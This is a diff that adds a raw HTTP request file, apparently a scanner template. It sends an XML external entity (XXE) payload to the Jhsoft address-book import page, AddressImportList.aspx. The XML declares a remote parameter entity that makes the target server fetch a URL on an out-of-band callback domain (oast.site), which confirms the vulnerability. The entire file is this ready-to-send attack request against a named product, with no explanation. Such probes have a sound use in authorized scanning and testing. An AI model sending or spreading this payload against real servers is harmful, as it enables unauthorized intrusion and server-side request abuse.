@@ -1,0 +1,13 @@
+POST /c6/Jhsoft.Web.addressbook/AddressImportList.aspx/ HTTP/1.1
+Host: 
+Accept-Encoding: gzip
+Connection: keep-alive
+Content-Length: 166
+Content-Type: application/xml
+User-Agent: Mozilla/5.0 (ZZ; Linux x86_64; rv:134.0) Gecko/20100101 Firefox/134.0
+
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE root [
+<!ENTITY % remote SYSTEM "http://d3vgo6fmei5a4h23cngghqqgira6guauj.oast.site/xxe_test">
+%remote;]>
+<root/>
